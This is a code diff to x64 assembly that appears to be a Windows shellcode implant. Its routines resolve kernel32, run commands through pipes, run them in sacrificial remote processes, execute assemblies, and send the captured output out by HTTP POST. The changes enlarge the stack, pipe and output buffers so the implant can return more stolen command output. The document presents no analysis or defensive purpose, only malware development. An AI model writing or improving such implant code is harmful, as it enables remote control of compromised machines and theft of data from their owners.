@@ -1,7 +1,7 @@
 start:
     cld
     mov rbp, rsp
-    sub rsp, 16384
+    sub rsp, 32768
     and rsp, 0xFFFFFFFFFFFFFFF0
 
 resolve_kernel32:
@@ -313,7 +313,7 @@ execute_with_pipes:
     lea rcx, [rbp - 136]
     lea rdx, [rbp - 144]
     lea r8, [rbp - 400]
-    xor r9, r9
+    mov r9d, 65536
 
     sub rsp, 32
     call [rbp - 32]
@@ -403,7 +403,7 @@ read_output_loop:
     cmp dword ptr [rbp - 160], 0
     je read_done
 
-    lea rdx, [rbp - 12192]
+    lea rdx, [rbp - 20192]
     add rdx, [rbp - 152]
     mov rcx, [rbp - 136]
     mov r8, 8000
@@ -422,7 +422,7 @@ read_output_loop:
     jz read_done
 
     add [rbp - 152], rax
-    cmp qword ptr [rbp - 152], 8000
+    cmp qword ptr [rbp - 152], 16000
     jb read_output_loop
 
 read_done:
@@ -506,7 +506,7 @@ send_post_request:
     xor r9, r9
     jmp post_send
 post_body_ptr:
-    lea r9, [rbp - 12192]
+    lea r9, [rbp - 20192]
 post_send:
     sub rsp, 48
     mov qword ptr [rsp + 32], rax
@@ -535,7 +535,7 @@ remote_sacrificial_exec:
     lea rcx, [rbp - 136]
     lea rdx, [rbp - 144]
     lea r8, [rbp - 400]
-    xor r9, r9
+    mov r9d, 65536
     sub rsp, 32
     call [rbp - 32]
     add rsp, 32
@@ -662,7 +662,7 @@ remote_se_read_loop:
     cmp dword ptr [rbp - 160], 0
     je remote_se_read_done
 
-    lea rdx, [rbp - 12192]
+    lea rdx, [rbp - 20192]
     add rdx, [rbp - 152]
     mov rcx, [rbp - 136]
     mov r8, 8000
@@ -677,7 +677,7 @@ remote_se_read_loop:
     test eax, eax
     jz remote_se_read_done
     add [rbp - 152], rax
-    cmp qword ptr [rbp - 152], 8000
+    cmp qword ptr [rbp - 152], 16000
     jb remote_se_read_loop
 
 remote_se_read_done:
@@ -885,7 +885,7 @@ asm_req_already_closed:
     lea rcx, [rbp - 136]
     lea rdx, [rbp - 144]
     xor r8, r8
-    xor r9, r9
+    mov r9d, 65536
     sub rsp, 32
     call [rbp - 32]
     add rsp, 32
@@ -943,7 +943,7 @@ read_assembly_output:
     cmp dword ptr [rbp - 160], 0
     je assembly_read_done
 
-    lea rdx, [rbp - 12192]
+    lea rdx, [rbp - 20192]
     add rdx, [rbp - 152]
     mov rcx, [rbp - 136]
     mov r8, 8000
@@ -958,7 +958,7 @@ read_assembly_output:
     test eax, eax
     jz assembly_read_done
     add [rbp - 152], rax
-    cmp qword ptr [rbp - 152], 8000
+    cmp qword ptr [rbp - 152], 16000
     jb read_assembly_output
 
 assembly_read_done:
